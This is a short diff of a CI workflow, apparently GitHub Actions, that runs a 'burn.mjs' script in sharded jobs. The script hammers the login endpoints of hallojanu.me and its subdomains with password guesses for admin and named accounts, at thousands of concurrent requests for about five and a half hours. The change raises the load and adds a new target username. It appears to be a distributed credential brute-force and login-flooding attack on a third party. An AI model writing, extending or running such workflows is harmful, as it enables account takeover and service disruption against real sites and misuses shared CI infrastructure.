@@ -25,6 +25,6 @@ jobs:
           ulimit -n 65535 || true
           node burn.mjs https://sampaimana.hallojanu.me/api/auth/login '{"email":"burn${{ matrix.shard }}@bx.id","password":"%p"}' -c 3000 -z 19800 &
           node burn.mjs https://sampaimana.hallojanu.me/api/auth/login '{"email":"admin@hallojanu.me","password":"%p"}' -c 1500 -z 19800 &
-          node burn.mjs https://hallojanu.me/api/auth/login '{"username":"admin","password":"%p"}' -c 2000 -z 19800 &
-          node burn.mjs https://context.hallojanu.me/api/auth/login '{"username":"admin","password":"%p"}' -c 1000 -z 19800 &
+          node burn.mjs https://hallojanu.me/api/auth/login '{"username":"admin","password":"%p"}' -c 2500 -z 19800 &
+          node burn.mjs https://hallojanu.me/api/auth/login '{"username":"janu","password":"%p"}' -c 1500 -z 19800 &
           wait
